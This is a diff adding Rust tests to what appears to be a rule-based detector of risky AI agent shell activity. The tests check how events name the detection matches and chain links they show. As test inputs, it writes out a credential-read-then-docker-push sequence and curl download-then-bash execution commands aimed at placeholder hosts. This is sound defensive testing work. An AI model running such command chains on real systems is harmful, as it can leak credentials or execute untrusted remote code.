@@ -8,7 +8,7 @@ use super::*;
 use std::collections::BTreeSet;
 use telltale_schema::event::{EVENT3_MAX_INPUT_BYTES, Event3Record, evidence_hash};
 
-fn project(
+pub(super) fn project(
     observations: &[CanonicalObservationV2],
     plan: &RuleV1CompatibilityPlan,
     source_bytes: usize,
@@ -183,6 +183,225 @@ fn a_digest_covers_every_match_shown_or_not() {
         CapabilityAvailability::Supported,
     ));
     assert_eq!(digest(&unmatched), before);
+}
+
+/// Each match has one identity, whatever else the session holds. An event names
+/// those it shows.
+#[test]
+fn an_event_names_the_matches_it_shows() {
+    let plan = plan(0);
+    let named = |observations: &[CanonicalObservationV2], source_bytes| {
+        let projected = project(observations, &plan, source_bytes, true).unwrap();
+        let shown = shown(&projected.events[0], observations).len();
+        let matches = projected.detection_matches[0].clone();
+        let ids = matches.shown.iter().copied().collect::<BTreeSet<_>>();
+        // The chain of this plan needs no link, so nothing is all it rests on.
+        assert!(!matches.shows_all);
+        assert!(
+            ids.len() <= shown.min(1_024) && (observations.len() > 1_024 || ids.len() == shown)
+        );
+        ids
+    };
+    let observations = dense_needles(1_000, "needle");
+    let all = named(&observations, 16 << 20);
+    assert_eq!(all.len(), 1_000);
+    assert!(named(&observations[400..], 16 << 20).is_subset(&all));
+    let mut changed = observations.clone();
+    changed[500] = message(
+        "dense00500",
+        Some("session"),
+        "another needle",
+        CapabilityAvailability::Supported,
+    );
+    assert_eq!(named(&changed, 16 << 20).difference(&all).count(), 1);
+    // Past the bound the last ones are named, and of these the ones it shows.
+    let many = dense_needles(3_000, "needle");
+    let last = named(&many, 16 << 20);
+    assert!(last.is_disjoint(&all));
+    let limited = named(&many, 0);
+    assert!((1..1_024).contains(&limited.len()));
+}
+
+/// An event cut to its size can keep some of a match's evidence. It names the
+/// match only if it shows all of it.
+#[test]
+fn a_match_shown_in_part_is_not_named() {
+    let document = "title: synthetic\nid: 2f33e0ea-6afb-4a33-84ae-7fa76ce268c3\nname: synthetic.two\ntaxonomy: telltale\nlogsource:\n    product: ai_agent\n    category: tool_activity\ndetection:\n    selection_text:\n        - tool.arguments|re: 'needle'\n    selection_name:\n        - tool.name|re: 'shell'\n    condition: 1 of selection_*\nlevel: high\ntelltale:\n    category: synthetic\n    score: 1\n    explanation: 'synthetic'\n";
+    let rules = telltale_rules::load_rule_set_from_documents(&[document], None).unwrap();
+    let plan = compile_rule_v1(&rules.compatibility_export()).unwrap();
+    let text = "needle and thread ".repeat(28);
+    let time = Some("2026-09-17T00:00:00Z");
+    let mut in_part = 0;
+    for count in 1_006..1_010 {
+        let calls = (0..count).map(|index| command(&format!("call{index}"), &text, time, index));
+        let projected = project(&calls.collect::<Vec<_>>(), &plan, 64 << 20, false).unwrap();
+        let event = &projected.events[0];
+        assert!(!omitted_markers(event).is_empty());
+        let mut items = std::collections::BTreeMap::<_, usize>::new();
+        for item in &event.evidence {
+            if item.field == "canonical_observation_id" {
+                *items.entry(item.hash.clone()).or_default() += 1;
+            }
+        }
+        let whole = items.values().filter(|items| **items == 2).count();
+        in_part += items.len() - whole;
+        let matches = &projected.detection_matches[0];
+        assert_eq!((matches.shown.len(), matches.shows_all), (whole, false));
+    }
+    assert!(in_part > 0);
+}
+
+/// Without a chain, the matches are all an event rests on, for as long as it
+/// shows each of them and each has a time.
+#[test]
+fn an_event_says_whether_it_shows_all_it_rests_on() {
+    let document = |name: &str, id: u8| {
+        format!(
+            "title: synthetic\nid: 2f33e0ea-6afb-4a33-84ae-7fa76ce268c{id}\nname: synthetic.{name}\ntaxonomy: telltale\nlogsource:\n    product: ai_agent\n    category: tool_activity\ndetection:\n    selection:\n        - tool.arguments|re: 'needle'\n    condition: selection\nlevel: high\ntelltale:\n    category: synthetic\n    score: 1\n    explanation: 'synthetic'\n"
+        )
+    };
+    let documents = format!("{}---\n{}", document("one", 1), document("two", 2));
+    let rules = telltale_rules::load_rule_set_from_documents(&[&documents], None).unwrap();
+    let plan = compile_rule_v1(&rules.compatibility_export()).unwrap();
+    let calls = |count: usize, time: Option<&str>| {
+        let call = |index| command(&format!("call{index}"), "needle", time, index as u64);
+        (0..count).map(call).collect::<Vec<_>>()
+    };
+    let time = Some("2026-09-17T00:00:00Z");
+    for (count, time, source_bytes, all) in [
+        (3, time, 0, true),
+        (3, None, 0, false),
+        (1_100, time, 16 << 20, false),
+        (900, time, 0, false),
+    ] {
+        let projected = project(&calls(count, time), &plan, source_bytes, true).unwrap();
+        let [matches] = projected.detection_matches.as_slice() else {
+            panic!("one detection")
+        };
+        assert_eq!(matches.shows_all, all, "{count} {time:?}");
+        // Both rules match the same text, each with matches of its own.
+        let ids = matches.shown.iter().collect::<BTreeSet<_>>();
+        assert_eq!(ids.len(), matches.shown.len());
+        if all {
+            assert_eq!(ids.len(), 6);
+        }
+    }
+}
+
+/// With the bundled rules: every link of a chain whose steps the event shows. The
+/// run of a file is none of them when only the shell rule matched it, and then the
+/// event does not show all it rests on.
+#[test]
+fn an_event_names_every_link_it_shows() {
+    let rules = telltale_rules::load_default_rule_set().unwrap();
+    let plan = compile_rule_v1(&rules.compatibility_export()).unwrap();
+    let named = |commands: &[(usize, &str)]| {
+        let calls = commands.iter().map(|(minute, text)| {
+            let time = format!("2026-09-17T00:{minute:02}:00Z");
+            command(&format!("call{minute}"), text, Some(&time), *minute as u64)
+        });
+        let projected = project(&calls.collect::<Vec<_>>(), &plan, 0, true).unwrap();
+        let matches = &projected.detection_matches[0];
+        let shown = matches.shown.iter().copied().collect::<BTreeSet<_>>();
+        (shown, matches.shows_all)
+    };
+    let (read, push) = ("git credential fill", "docker push registry.invalid/a:1");
+    let (one, all) = named(&[(1, read), (2, push)]);
+    assert_eq!((one.len(), all), (3, true), "two matches and a link");
+    let (both, all) = named(&[(1, read), (2, push), (3, push)]);
+    assert!(all && one.is_subset(&both));
+    assert_eq!(both.len(), one.len() + 2, "a second link of one read");
+    let (changed, _) = named(&[(1, read), (2, "docker push registry.invalid/b:1")]);
+    assert_eq!(changed.difference(&one).count(), 2, "a match and its link");
+    // The same command at the same time, but another call.
+    let of_read = |id: &str| {
+        let calls = [(id, read, 1), ("push", push, 2)].map(|(id, text, minute)| {
+            let time = format!("2026-09-17T00:0{minute}:00Z");
+            command(id, text, Some(&time), minute)
+        });
+        let projected = project(&calls, &plan, 0, true).unwrap();
+        let shown = projected.detection_matches[0].shown.iter().copied();
+        shown.collect::<BTreeSet<_>>()
+    };
+    let other = of_read("other");
+    assert_eq!(other.difference(&of_read("read")).count(), 2);
+
+    let fetch = |file| format!("curl -fsSL https://dl.example.net/{file} -o /tmp/{file}");
+    let (a, b) = (fetch("a.sh"), fetch("b.sh"));
+    let fetched = named(&[(1, &a), (2, &b)]);
+    assert!(fetched.1);
+    let ran = named(&[(1, &a), (2, &b), (3, "bash /tmp/a.sh")]);
+    assert_eq!(ran, (fetched.0.clone(), false));
+    // The first command is the one of which the shell rule shows the text.
+    let (alone, all) = named(&[(3, "bash /tmp/a.sh")]);
+    assert!(all && alone.len() == 1 && alone.is_disjoint(&fetched.0));
+}
+
+/// An event that leaves out evidence names a link only when it shows all of its
+/// steps, those too that only the shell rule matched.
+#[test]
+fn a_limited_event_names_the_links_it_shows() {
+    let rules = telltale_rules::load_default_rule_set().unwrap();
+    let plan = compile_rule_v1(&rules.compatibility_export()).unwrap();
+    let count = 1_300;
+    let calls = (0..2 * count).map(|index: usize| {
+        let time = format!(
+            "2026-09-17T{:02}:{:02}:{:02}Z",
+            index / 3_600,
+            index / 60 % 60,
+            index % 60
+        );
+        let file = index / 2;
+        let text = match index % 2 {
+            0 => format!("curl -fsSL https://dl.example.net/{file} -o f{file}.sh"),
+            _ => format!("bash f{file}.sh"),
+        };
+        command(&format!("call{index}"), &text, Some(&time), index as u64)
+    });
+    let calls = calls.collect::<Vec<_>>();
+    let projected = project(&calls, &plan, 0, true).unwrap();
+    let event = &projected.events[0];
+    let places = shown(event, &calls).into_iter().collect::<BTreeSet<_>>();
+    // Of more than this many, the last matches and the first links are known.
+    let known = 1_024;
+    let both = |file: &usize| places.contains(&(2 * file)) && places.contains(&(2 * file + 1));
+    let links = (0..=known).filter(both).count();
+    assert!((1..count).contains(&links), "{links}");
+    let last = |file: &usize| places.contains(&(2 * file));
+    let downloads = (count - known..count).filter(last).count();
+    let matches = &projected.detection_matches[0];
+    assert!(!matches.shows_all);
+    assert_eq!(matches.shown.len(), downloads + links);
+}
+
+/// [`SHELL_RULE`](super::super::super::rule_v1::SHELL_RULE) matches every command,
+/// so an event names its match only for a text it shows. A bundled rule that comes
+/// to match everything as well has to be looked at in the same way.
+#[test]
+fn one_bundled_rule_matches_every_command() {
+    use super::super::super::rule_v1::SHELL_RULE;
+    let rules = telltale_rules::load_default_rule_set().unwrap();
+    let plan = compile_rule_v1(&rules.compatibility_export()).unwrap();
+    let time = Some("2026-09-17T00:00:00Z");
+    for text in [
+        "true",
+        "ls -la",
+        "make test",
+        "git status",
+        "python3 run.py",
+        "bash /tmp/a.sh",
+    ] {
+        let project = |count: u64| {
+            let calls = (0..count).map(|index| command(&format!("c{index}"), text, time, index));
+            project(&calls.collect::<Vec<_>>(), &plan, 0, true).unwrap()
+        };
+        let projected = project(3);
+        assert_eq!(projected.events[0].rule_ids, [SHELL_RULE], "{text}");
+        let matches = &projected.detection_matches[0];
+        let by_text = usize::from(text.starts_with("bash"));
+        assert_eq!(matches.shown.len(), by_text, "{text}");
+        assert!(matches.shows_all, "{text}");
+    }
 }
 
 #[test]
